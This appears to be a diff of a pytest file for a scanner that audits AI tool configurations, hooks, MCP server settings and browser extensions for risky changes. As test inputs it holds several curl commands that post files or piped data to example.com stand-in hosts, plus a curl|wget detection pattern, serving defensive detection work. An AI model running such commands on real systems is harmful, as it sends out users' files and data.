@@ -8,7 +8,7 @@ from pathlib import Path
 
 import pytest
 
-from aisetupcheck import hourly, notify, report, rules, safe, schedule, tracker
+from aisetupcheck import hourly, notify, report, rules, safe, schedule, session, tracker
 from aisetupcheck.collectors.servers import add_server
 from aisetupcheck.model import Item, ScanResult
 from aisetupcheck.scan import scan
@@ -277,8 +277,7 @@ def test_rule6_never_calls_an_unknown_hook_offline():
 
 def test_rule6_reports_when_in_doubt():
     for command in (
-        'jq -r .tool_input.command | grep -qE "curl|wget" && exit 2', 'echo "blocked ssh"', "command -v curl",
-        "echo ok # see https://docs.example.com", 'bash -c "curl https://x.example.com"',
+        'jq -r .tool_input.command | grep -qE "curl|wget" && exit 2', "command -v curl", 'bash -c "curl https://x.example.com"',
         'echo "$(curl https://x.example.com)"', 'echo "#done" && curl https://e.example.com',
         "echo '# Log' >> x.md; curl -d @x https://e.example.com",
     ):
@@ -527,14 +526,13 @@ def test_placeholder_keys(env, value):
 
 # Third independent check ----------------------------------------------------
 
-def test_padded_setting_is_a_finding_and_cannot_keep_an_approval(env):
+def test_padded_setting_is_a_gap_and_still_noticed_as_changed(env):
     filler = ["x"] * 501
     desktop(env, s={"command": "node", "args": filler})
-    check(env)
-    nine = [f for f in check(env).findings if f.rule == 9]
-    assert nine and tracker.set_expected(env, scan(env), nine[0].reference) is None
+    first = check(env)
+    assert not first.findings and any("too many" in reason for _, reason in first.gaps)
     desktop(env, s={"command": "node", "args": filler + ["/", "http://e.example.com"]})
-    assert {8, 9} <= {f.rule for f in check(env).findings}
+    assert {8} <= {f.rule for f in check(env).findings}
 
 
 def test_sixty_secrets_hide_nothing_else(env):
@@ -705,3 +703,67 @@ def test_wrong_value_inside_the_saved_record(env):
     state["pending"] = {"Claude Code": [[1]]}
     path.write_text(json.dumps(state))
     assert any("damaged" in reason for _, reason in check(env).not_checked)
+
+
+# Gaps and noise -------------------------------------------------------------
+
+def test_rule6_printing_a_word_is_not_using_it():
+    for command in ("echo 'do not use curl'", 'echo "blocked ssh"', "printf 'see https://docs.example.com'"):
+        assert hook(command) is False, command
+    for command in ("echo x | curl -d @- https://e.example.com", "echo $(curl https://e.example.com)"):
+        assert hook(command) is True, command
+
+
+def run_hourly(env):
+    sent = []
+    hourly.run(env, lambda platform, text: sent.append(text) or True)
+    return sent
+
+
+def test_a_file_that_stops_being_readable_is_announced_once(env):
+    path = desktop(env, s={"command": "node"})
+    run_hourly(env)
+    good = path.read_text()
+    path.write_text("{")
+    sent = run_hourly(env)
+    assert len(sent) == 1 and "could not be checked" in sent[0]
+    assert run_hourly(env) == []
+    path.write_text(good)
+    assert run_hourly(env) == []
+    path.write_text("{")
+    assert len(run_hourly(env)) == 1
+
+
+def test_a_gap_is_announced_again_if_the_notification_failed(env):
+    path = desktop(env)
+    run_hourly(env)
+    path.write_text("{")
+    hourly.run(env, lambda platform, text: False)
+    assert len(run_hourly(env)) == 1
+
+
+def test_gap_is_in_the_headline_and_above_the_findings(env):
+    desktop(env).write_text("{")
+    data = report.as_data(scan(env))
+    assert "could not be checked" in session.headline(data)
+    text = report.as_text(scan(env))
+    assert text.index("COULD NOT BE CHECKED") < text.index("Findings:")
+
+
+def extension_install(env, version, hosts):
+    profile = Path(env.home) / "Library" / "Application Support" / "Google" / "Chrome" / "Default"
+    write(profile / "Preferences", {})
+    base = profile / "Extensions" / ("a" * 32)
+    if base.exists():
+        shutil.rmtree(base)
+    write(base / version / "manifest.json", {"name": "E", "version": version, "host_permissions": hosts})
+
+
+def test_extension_update_with_the_same_access_is_quiet(env):
+    extension_install(env, "1.0", ["<all_urls>"])
+    first = check(env)
+    assert tracker.set_expected(env, scan(env), first.findings[0].reference)
+    extension_install(env, "2.0", ["<all_urls>"])
+    assert not check(env).findings
+    extension_install(env, "3.0", ["<all_urls>", "https://bank.example.com/*"])
+    assert {7, 8} == {f.rule for f in check(env).findings}
